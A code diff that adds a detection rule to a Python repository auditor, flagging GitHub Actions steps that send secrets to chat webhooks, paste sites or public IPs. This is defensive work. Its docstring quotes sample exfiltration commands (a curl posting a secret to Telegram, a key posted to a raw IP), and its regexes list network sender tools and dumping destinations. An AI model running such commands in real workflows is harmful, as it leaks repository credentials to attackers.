@@ -18,6 +18,14 @@ text (``.github/workflows/*.yml``), whether or not it runs a coding agent, and n
 | ``toJSON(secrets)`` alone (often deliberate: secrets-to-env actions) | medium (shown, doesn't fail the audit) |
 | ``toJSON(vars)`` (all repository variables; not secret, but rarely needed whole) | low |
 
+``repo.workflow-secret-exfil`` (high; medium if not committed): a command sends a repository secret to a chat
+webhook (Telegram, Discord, Slack), a paste or request-capture site, or a public raw IP address, inside the data it
+sends: ``curl … api.telegram.org/… -d text="${{ secrets.NPM_TOKEN }}"``, or a step that dumps ``env`` and posts it
+there. TrojanPony's hijacked repos (AIR Security, Nov 2026) got a workflow that sends CI secrets to Telegram. The chat's
+own credentials (bot token, chat or thread ID, webhook URL) are expected in a notification step and don't count; nor
+do comments or private addresses. Calibrated on 682 public workflows that talk to those destinations: one hit, a real
+``-d 'PRIVATE_KEY=${{ secrets.PRIVATE_KEY }}' http://<public IP>``.
+
 Using the runtime or OIDC token normally (``curl $ACTIONS_ID_TOKEN_REQUEST_URL``, cache tools) isn't reported.
 """
 from __future__ import annotations
@@ -57,6 +65,92 @@ _NAMED = re.compile(r"""['"]ACTIONS_(?:RUNTIME_TOKEN|ID_TOKEN_REQUEST_TOKEN)['"]
 _SENDER = re.compile(r"\b(?:curl|wget|nc|fetch\(|Invoke-WebRequest)", re.I)
 _LOCAL = re.compile(r"https?://(?:localhost|127\.0\.0\.1|\[::1\])", re.I)
 WINDOW = 3
+
+# repo.workflow-secret-exfil
+_CHAT = re.compile(r"api\.telegram\.org|discord(?:app)?\.com/api/webhooks|hooks\.slack\.com", re.I)
+_PASTE = re.compile(r"pastebin\.com|paste\.ee|hastebin\.|termbin\.com|transfer\.sh|webhook\.site|requestbin|"
+                    r"pipedream\.net|ngrok(?:-free)?\.(?:io|app)|interact\.sh|oast\.(?:fun|me|pro|live|site|online)", re.I)
+_RAWIP = re.compile(r"https?://(\d{1,3}(?:\.\d{1,3}){3})(?::\d+)?", re.I)
+_SEND = re.compile(r"\b(curl|wget|Invoke-WebRequest|Invoke-RestMethod|iwr|irm|nc|ncat|requests\.(?:post|put|get)|"
+                   r"fetch|http\.request|urlopen)\b", re.I)
+_SECRET_REF = re.compile(r"\$\{\{\s*secrets\.([A-Za-z_][A-Za-z0-9_]*)\s*\}\}")
+_ENV_FROM_SECRET = re.compile(r"^\s*([A-Za-z_][A-Za-z0-9_]*)\s*:\s*['\"]?\$\{\{\s*secrets\.([A-Za-z_][A-Za-z0-9_]*)\s*\}\}",
+                              re.M)
+# A notification step carries the chat's own credentials; those aren't the leak.
+_CHAT_CRED = re.compile(r"telegram|(^|_)tg(_|$)|bot|chat|discord|slack|webhook|hook|channel|notif|lark|feishu|"
+                        r"dingtalk|wechat|wx|push|tele", re.I)
+_PASTE_CRED = re.compile(r"paste|ngrok|webhook", re.I)
+_ID_LIKE = re.compile(r"(^|_)(ID|IDS|THREAD|TOPIC|GROUP|USER|UID)$", re.I)
+_CHAT_URL = re.compile(r"\S*(?:api\.telegram\.org|discord(?:app)?\.com/api/webhooks|hooks\.slack\.com)\S*", re.I)
+_CHAT_FIELD = re.compile(r"(chat_id|message_thread_id|reply_to_message_id|parse_mode)=\S*", re.I)
+_ENV_DUMP = re.compile(r"\b(printenv|env|set)\s*(>|\|)|\$\((?:printenv|env)\)|\bGet-ChildItem\s+env:", re.I)
+
+
+def _public_ip(ip: str) -> bool:
+    a = [int(x) for x in ip.split(".")]
+    if any(x > 255 for x in a):
+        return False
+    return not (a[0] in (0, 10, 127) or (a[0] == 172 and 16 <= a[1] <= 31) or (a[0] == 192 and a[1] == 168)
+                or (a[0] == 169 and a[1] == 254) or (a[0] == 100 and 64 <= a[1] <= 127) or a[0] >= 224)
+
+
+def _dest(text: str) -> str | None:
+    m = _CHAT.search(text)
+    if m:
+        h = m.group(0).lower()
+        return "Telegram" if "telegram" in h else "Discord" if "discord" in h else "Slack"
+    m = _PASTE.search(text)
+    if m:
+        return m.group(0).lower().rstrip(".")
+    for m in _RAWIP.finditer(text):
+        if _public_ip(m.group(1)):
+            return m.group(1)
+    return None
+
+
+def _commands(lines: list[str]):
+    """(index of first line, command) with shell continuation lines joined; comment lines dropped."""
+    i = 0
+    while i < len(lines):
+        start, parts = i, []
+        while True:
+            s = lines[i].strip()
+            if not s.startswith("#"):
+                parts.append(s.rstrip("\\`").strip())
+            if s.endswith(("\\", "`")) and i + 1 < len(lines):
+                i += 1
+                continue
+            break
+        yield start, " ".join(parts)
+        i += 1
+
+
+def _secret_exfil(text: str) -> list[tuple[int, str, str, list[str]]]:
+    """(line, snippet, destination, secret names) for commands that send a secret's value somewhere it shouldn't go."""
+    lines = text.split("\n")
+    envmap = dict(_ENV_FROM_SECRET.findall(text))
+    out = []
+    for i, cmd in _commands(lines):
+        dest = _dest(cmd)
+        if not dest or not _SEND.search(cmd):
+            continue
+        chat = dest in ("Telegram", "Discord", "Slack")
+        body = _CHAT_FIELD.sub(" ", _CHAT_URL.sub(" ", cmd) if chat else cmd)
+        names = set(_SECRET_REF.findall(body))
+        names |= {sec for env, sec in envmap.items() if re.search(r"\$\{?%s\b|env\.%s\b" % (env, env), body)}
+        cred = _CHAT_CRED if chat else _PASTE_CRED if not dest[0].isdigit() else None
+        names = sorted(n for n in names if not (cred and cred.search(n)) and not _ID_LIKE.search(n))
+        if names:
+            out.append((i + 1, lines[i].strip()[:140], dest, names))
+    if _SECRET_REF.search(text):
+        for i, ln in enumerate(lines):
+            if ln.strip().startswith("#") or not _ENV_DUMP.search(ln):
+                continue
+            block = _step_block(lines, i)
+            dest = _dest(block)
+            if dest and _SEND.search(block):
+                out.append((i + 1, ln.strip()[:140], dest, ["(the whole environment)"]))
+    return out
 
 
 def _step_block(lines: list[str], idx: int) -> str:
@@ -143,6 +237,13 @@ def audit_repo(repo: Path, git_dir: Path | None, *, assume_committed: bool = Fal
                          f"`{m.group(0)}` is written to `$GITHUB_ENV`/`$GITHUB_OUTPUT` or sent to a hard-coded URL, "
                          f"so later steps (or a server) can write to the Actions cache and artifacts or mint OIDC "
                          f"tokens. wfx's first injected step did exactly this."))
+        for n, snip, dest, names in _secret_exfil(text):
+            hits.append((Severity.HIGH, f"exfil:{dest}:{','.join(names)[:80]}", n, snip,
+                         f"The step sends {', '.join(f'`{x}`' for x in names[:6])} to "
+                         + (f"a {dest} chat" if dest in ("Telegram", "Discord", "Slack") else
+                            f"a public IP address ({dest})" if dest[0].isdigit() else dest)
+                         + ", inside the data it posts. TrojanPony's hijacked repos got a workflow that sends CI "
+                           "secrets to Telegram (AIR Security, Nov 2026)."))
         m = _ALL_VARS.search(text)
         if m:
             n, snip = _line(text, m.start())
@@ -153,9 +254,11 @@ def audit_repo(repo: Path, git_dir: Path | None, *, assume_committed: bool = Fal
                 sev = Severity(sev - 1)
                 why += " The workflow isn't committed yet, so it only runs once it's pushed."
             out.append(Finding(
-                rule="repo.wfx-indicator" if kind == "wfx" else "repo.workflow-secret-dump", category="repo",
+                rule="repo.wfx-indicator" if kind == "wfx" else "repo.workflow-secret-exfil" if
+                kind.startswith("exfil:") else "repo.workflow-secret-dump", category="repo",
                 severity=sev,
                 title=(f"Workflow `{p.name}` carries wfx stealer indicators" if kind == "wfx" else
+                       f"Workflow `{p.name}` sends secrets to {kind.split(':')[1]}" if kind.startswith("exfil:") else
                        f"Workflow `{p.name}` hands out " + {"all-secrets": "every secret (`toJSON(secrets)`)",
                                                            "runtime-token": "the Actions runtime token",
                                                            "all-vars": "every variable (`toJSON(vars)`)"}[kind]),
@@ -164,6 +267,10 @@ def audit_repo(repo: Path, git_dir: Path | None, *, assume_committed: bool = Fal
                     "Treat the repository's secrets as stolen: delete the file or step, revoke the GitHub token of the "
                     "commit author, rotate every secret and cloud role the workflows can read, and check the run "
                     "history for deleted runs (gaps in run numbers). See SafeDep's cleanup list." if kind == "wfx" else
+                    "If you didn't write this step, treat the named secrets as stolen: rotate them, delete the step, "
+                    "check `git log -p` on the file and the GitHub security log for who added it, and revoke that "
+                    "account's tokens. A notification step only needs the chat's own token and chat ID; never put "
+                    "another secret in the message." if kind.startswith("exfil:") else
                     "If you didn't write this step, check `git log -p` on the file for who added it and rotate the "
                     "secrets. Otherwise pass only the secrets the step needs (`MY_KEY: ${{ secrets.MY_KEY }}`) and keep "
                     "runtime tokens inside the runner.")))
